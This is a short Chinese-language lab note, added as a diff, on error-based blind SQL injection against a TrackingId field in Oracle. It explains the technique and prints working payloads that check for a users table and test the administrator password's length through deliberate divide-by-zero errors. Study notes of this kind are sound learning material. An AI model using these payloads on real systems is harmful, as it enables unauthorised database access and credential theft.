@@ -1,0 +1,11 @@
+# 实验-基于报错的盲注
+
+和布尔盲注不同的是，本题不管布尔条件是否成立，输出没有变化。
+但是错误的语法会报错。
+
+比如确认是否有users这张表，用TrackingId=xyz'||(SELECT '' FROM users WHERE ROWNUM = 1)||'
+                          # ||是拼接，如果存在users这张表，select语句返回NULL，拼接完后ID不变，所以能通过
+要注意的是||和 AND两个不同级，AND 后面要接有bool值的语句。
+如：MyNeiRpkRDxvIQW4'||(SELECT CASE WHEN LENGTH(password)>20 THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+和：MyNeiRpkRDxvIQW4' and (SELECT CASE WHEN LENGTH(password)>20 THEN TO_CHAR(1/0) ELSE 'a' END FROM users WHERE username='administrator')='a
+效果是一样的，to_char是Oracle语法。
